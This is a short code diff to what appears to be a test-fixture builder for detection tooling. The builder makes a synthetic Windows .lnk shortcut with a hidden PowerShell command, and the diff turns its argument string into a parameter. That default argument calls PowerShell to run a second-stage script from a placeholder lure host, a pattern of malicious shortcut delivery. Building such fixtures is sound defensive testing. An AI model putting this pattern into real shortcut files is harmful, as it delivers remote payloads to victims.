@@ -607,7 +607,9 @@ def _build_minimal_ole2_vba_blob() -> bytes:
     return bytes(buf)
 
 
-def build_lnk_delivery_fixture() -> bytes:
+def build_lnk_delivery_fixture(
+    args_text: str = "-NoProfile -File https://lure.example.invalid/stage2.ps1",
+) -> bytes:
     """Build a synthetic Windows MS-SHLLINK (.lnk) with hidden PowerShell LOLBin & TrackerDataBlock."""
     header = bytearray(76)
     header[0:20] = (
@@ -635,7 +637,6 @@ def build_lnk_delivery_fixture() -> bytes:
     )
 
     # StringData: COMMAND_LINE_ARGUMENTS (UTF-16LE, benign RFC 2606 synthetic fixture safe from host AV)
-    args_text = "-NoProfile -File https://lure.example.invalid/stage2.ps1"
     args_bytes = struct.pack("<H", len(args_text)) + args_text.encode("utf-16-le")
 
     # ExtraData: TrackerDataBlock (0xA0000003, 96 bytes)
